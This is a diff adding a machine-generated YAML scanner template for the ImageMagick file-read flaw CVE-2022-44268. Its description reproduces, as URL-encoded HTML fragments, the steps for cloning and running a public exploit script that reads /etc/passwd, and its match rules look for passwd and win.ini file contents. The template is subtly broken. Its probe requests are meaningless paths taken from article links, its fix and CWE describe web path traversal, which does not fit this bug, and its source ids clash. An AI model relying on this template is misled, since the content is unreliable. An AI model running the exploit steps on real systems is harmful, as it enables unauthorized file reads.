@@ -1,0 +1,131 @@
+Id:
+VulnIde: 'vuln-Tss-5778'
+Name: 'CVE-2022-44268-ImageMagick 存在任意文件读取漏洞（POC公开）'
+CVEId: 'CVE-2022-44268'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/script/license.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/imagemagick-zero-days/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2022-44268-ImageMagick 存在任意文件读取漏洞（POC公开）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#漏洞利用图片Magick-UTE-2022-44268%3Cbr%3E
+  易于利用Image Magick任意文件读取漏洞的bash脚本UTE-2022-44268%3C/p%3E
+  %3Ch2%3EImage Magic版本生效%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EVersion: ImageMagick 6.9.11-60 Q16 x86_64 2021-01-25 https://imagemagick.org
+  Copyright: (C) 1999-2021 ImageMagick Studio LLC
+  License: https://imagemagick.org/script/license.php
+  Features: Cipher DPC Modules OpenMP(4.5)
+  Delegates (built-in): bzlib djvu fftw fontconfig freetype heic jbig jng jp2 jpeg lcms lqr ltdl lzma openexr pangocairo png tiff webp wmf x xml zlib
+  %3C/pre%3E
+  %3Cp%3E##需要安装的包%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esudo apt-get install imagemagick exiftool pngcrush exiv2 -y
+  %3C/pre%3E
+  %3Ch1%3E# 设置%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/atici/Exploit-for-ImageMagick-CVE-2022-44268.git
+  cd Exploit-for-ImageMagick-CVE-2022-44268
+  chmod 750 script.sh
+  %3C/pre%3E
+  %3Cp%3E##用途%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E./script.sh -p [Path to Read] [PNG Image] [Output[Optional, if not used defaults to pngout.png]]
+  ./script.sh -d [PNG]
+  Examples
+  ./script.sh -p /etc/passwd sample.png output.png
+  ./script.sh -d pngout.png
+  Options
+  -h = Show h
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-10294）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110294
+  https://github.com/atici/Exploit-for-ImageMagick-CVE-2022-44268
+  https://github.com/atici/Exploit-for-ImageMagick-CVE-2022-44268.git
+  https://github.com/duc-nt/CVE-2022-44268-ImageMagick-Arbitrary-File-Read-PoC.git
+  https://github.com/duc-nt/CVE-2022-44268-ImageMagick-Arbitrary-File-Read-PoC.git%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2022-44268-ImageMagick 存在任意文件读取漏洞（POC公开）
+    Description: |
+      【语料描述】CVE-2022-44268-ImageMagick 存在任意文件读取漏洞（POC公开）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#漏洞利用图片Magick-UTE-2022-44268%3Cbr%3E
+      易于利用Image Magick任意文件读取漏洞的bash脚本UTE-2022-44268%3C/p%3E
+      %3Ch2%3EImage Magic版本生效%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EVersion: ImageMagick 6.9.11-60 Q16 x86_64 2021-01-25 https://imagemagick.org
+      Copyright: (C) 1999-2021 ImageMagick Studio LLC
+      License: https://imagemagick.org/script/license.php
+      Features: Cipher DPC Modules OpenMP(4.5)
+      Delegates (built-in): bzlib djvu fftw fontconfig freetype heic jbig jng jp2 jpeg lcms lqr ltdl lzma openexr pangocairo png tiff webp wmf x xml zlib
+      %3C/pre%3E
+      %3Cp%3E##需要安装的包%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esudo apt-get install imagemagick exiftool pngcrush exiv2 -y
+      %3C/pre%3E
+      %3Ch1%3E# 设置%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/atici/Exploit-for-ImageMagick-CVE-2022-44268.git
+      cd Exploit-for-ImageMagick-CVE-2022-44268
+      chmod 750 script.sh
+      %3C/pre%3E
+      %3Cp%3E##用途%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E./script.sh -p [Path to Read] [PNG Image] [Output[Optional, if not used defaults to pngout.png]]
+      ./script.sh -d [PNG]
+      Examples
+      ./script.sh -p /etc/passwd sample.png output.png
+      ./script.sh -d pngout.png
+      Options
+      -h = Show h
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-10294）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-10294)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-10294). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
